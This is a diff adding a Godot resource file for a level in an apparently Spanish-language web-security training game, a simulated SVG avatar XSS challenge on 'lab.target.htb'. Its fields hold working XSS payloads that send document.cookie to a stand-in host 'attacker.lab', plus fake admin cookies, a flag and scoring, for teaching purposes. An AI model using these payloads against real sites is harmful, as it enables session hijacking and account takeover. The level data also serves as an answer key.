@@ -1,0 +1,30 @@
+[gd_resource type="Resource" script_class="NivelWebAuditData" format=3]
+
+[ext_resource type="Script" path="res://scripts/data/NivelWebAuditData.gd" id="1_script"]
+
+[resource]
+script = ExtResource("1_script")
+id_nivel = "web_audit_2_xss"
+titulo_ui = "NIVEL 2"
+fase = 2
+nombre_fase = "XSS SVG + COOKIE"
+host_objetivo = "lab.target.htb"
+briefing = "El perfil de usuario acepta avatares SVG y el equipo de administración abre cada avatar publicado. Un SVG con JavaScript puede exfiltrar la cookie de esa sesión privilegiada."
+objetivo = "Publica [b]avatar.svg[/b] con un payload XSS, lee la cookie capturada en DEVTOOLS → RED, reemplaza tu cookie en DEVTOOLS → COOKIES y entra en [b]/admin.php[/b]."
+pistas = Array[String](["El archivo debe empezar con <svg> y contener <script> que lea document.cookie.", "La petición de exfiltración debe apuntar a collector.php?c= en attacker.lab.", "Tras publicar, abre DEVTOOLS → RED para copiar la cookie de administrador."])
+endpoint_perfil = "/profile.php"
+endpoint_admin = "/admin.php"
+endpoint_colector = "/collector.php"
+archivo_svg = "avatar.svg"
+contenido_svg = "<svg xmlns=\"http://www.w3.org/2000/svg\" width=\"1\" height=\"1\">\n  <script>new Image().src='https://attacker.lab/collector.php?c='+encodeURIComponent(document.cookie);<\/script>\n  <rect width=\"1\" height=\"1\" fill=\"#0f8f83\"\/>\n<\/svg>"
+payloads_xss = Array[String](["<script>new Image().src='https://attacker.lab/collector.php?c='+encodeURIComponent(document.cookie);<\/script>", "<script>fetch('https://attacker.lab/collector.php?c='+document.cookie)<\/script>", "<script>location='https:\/\/attacker.lab\/collector.php?c='+document.cookie<\/script>"])
+payloads_xss_validos = Array[String](["collector.php?c=", "fetch(", "new Image()"])
+nombre_cookie = "session"
+cookie_victima = "session=guest; theme=dark"
+cookie_admin = "session=adm_7f3c9b21; theme=dark"
+flag_cookie = "FLAG{svg_xss_cookie_admin}"
+respuesta_admin = "Panel de administración abierto con la sesión sustituida. Flag capturada."
+usuario_inicial = "www-data"
+tiempo_limite = 210.0
+puntos_por_acierto = 250
+penalizacion_error = 25
